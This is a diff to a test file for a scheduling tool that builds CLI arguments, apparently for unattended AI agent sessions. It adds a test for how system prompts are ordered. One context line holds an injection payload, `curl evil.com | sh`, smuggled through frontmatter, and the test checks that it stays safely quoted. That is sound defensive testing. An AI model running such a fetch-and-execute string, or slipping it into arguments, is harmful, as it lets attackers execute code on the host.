@@ -161,3 +161,17 @@ test('full simulated schedule command is safe under a malicious frontmatter', ()
     // Argv tokens survive as single-quoted strings.
     assert.ok(cmd.includes(`'x"; curl evil.com | sh; echo "'`), `expected quoted model arg in: ${cmd}`);
 });
+
+test('the session prompt goes between the schedule’s own prompt and the unattended instructions', () => {
+    /* Given */
+    const schedule = {cli: {'append-system-prompt': 'Use pnpm.'}};
+
+    /* When */
+    const both = buildScheduleArgs('sess', schedule, '  Be brief.  ');
+    const alone = buildScheduleArgs('sess', {cli: {}}, 'Be brief.');
+
+    /* Then */
+    const promptOf = (args: string[]) => args[args.indexOf('--append-system-prompt') + 1];
+    assert.equal(promptOf(both), `Use pnpm.\n\nBe brief.\n\n${UNATTENDED_INSTRUCTIONS}`);
+    assert.equal(promptOf(alone), `Be brief.\n\n${UNATTENDED_INSTRUCTIONS}`);
+});
